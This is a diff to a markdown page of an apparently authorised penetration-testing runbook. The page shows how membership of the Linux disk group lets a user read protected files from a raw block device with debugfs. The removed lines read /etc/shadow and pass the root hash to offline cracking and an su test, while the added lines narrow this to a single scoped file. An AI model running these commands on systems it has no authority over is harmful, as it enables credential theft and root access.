@@ -1,45 +1,43 @@
 # LPRIV-20. Disk group read of a protected file
 
-**Run this when:** `id` shows `disk`, or a block device is readable/writable by the current user.
+**Run this when:** `id` shows `disk`, or a block device is readable by the current user, and an exact file on a local filesystem is relevant to the next step.
 
 ## Confirm the block-device boundary
 
-Disk group and block devices:
+Filesystem containing the observed file:
 
 ```bash
 id
-lsblk -f 2>/dev/null || df -hT
-findmnt -no SOURCE /
+findmnt -T '<EXACT_RELEVANT_FILE>' -no SOURCE,FSTYPE
 lsblk -o NAME,PATH,FSTYPE,MOUNTPOINT
-ls -l /dev/mapper/ /dev/sd* /dev/vd* /dev/nvme* 2>/dev/null
 ```
 
-**Look for:** the exact `SOURCE` mounted at `/` if the target file is under `/etc` or `/root`. `lsblk -f` names the filesystem, while `findmnt` and the `PATH` column show its device path. An `LVM2_member` partition contains a logical volume; use the mapped filesystem device shown for `/`, not the containing partition.
+**Look for:** the source and filesystem type of the mount containing the exact file. Match that source to the full `PATH` in `lsblk`. An `LVM2_member` partition contains a logical volume; use the mapped filesystem device, not the containing partition. If the mount is not backed by a local ext2/3/4 block device, this `debugfs` procedure does not apply.
 
 Resolved device permissions:
 
 ```bash
-ls -lL -- "$(findmnt -no SOURCE /)"
+ls -lL -- '<EXACT_FILESYSTEM_DEVICE>'
 ```
 
-For a file on another mount, identify that file's filesystem before choosing a device. `debugfs` applies to ext2/3/4 filesystems.
+The symlink's own mode is not the block device's mode. Continue only if the current identity can read the resolved device.
 
 ## Verify the filesystem, then read one protected file
 
-**If found:** use the exact readable ext2/3/4 device identified above. First compare a known file with the live host to confirm that `debugfs` is reading the intended filesystem. `debugfs` is read-only unless `-w` is specified.
+**If found:** choose a known readable file on that same filesystem. Compare its `debugfs` output with the live file to confirm the device and internal path. `debugfs` is read-only unless `-w` is specified.
 
 Verify a known file:
 
 ```bash
-debugfs -R 'cat /etc/passwd' '<FILESYSTEM_DEVICE_SHOWN_FOR_ROOT>'
+debugfs -R 'cat <KNOWN_FILE_ON_THIS_FILESYSTEM>' '<EXACT_FILESYSTEM_DEVICE>'
 ```
 
-If the expected accounts appear, read the protected file from the same device.
+If the contents match, read only the exact file relevant to the current lead.
 
 Read protected file:
 
 ```bash
-debugfs -R 'cat /etc/shadow' '<FILESYSTEM_DEVICE_SHOWN_FOR_ROOT>'
+debugfs -R 'cat <EXACT_RELEVANT_FILE>' '<EXACT_FILESYSTEM_DEVICE>'
 ```
 
-**Look for:** a usable root hash in the `root:` entry. Keep the hash private. Send that one line to [PASS-02](./pass-02.md) for offline cracking; if a password is recovered, test it once with `su - root` and verify the changed identity at [LPRIV-15](./lpriv-15.md). If `/etc/shadow` is not on the selected filesystem or the read fails, check the device and mount mapping again before drawing a conclusion. `disk` also grants write access to the device, so leave `debugfs -w` unused.
+**Look for:** only the evidence that motivated this file read. A captured password hash goes to [PASS-02](./pass-02.md); a recovered credential is tested only against its observed account or service, then a changed identity goes to [LPRIV-15](./lpriv-15.md). If the read fails, recheck the mount, device, and path before drawing a conclusion. `disk` may also grant write access to the device; leave `debugfs -w` unused.
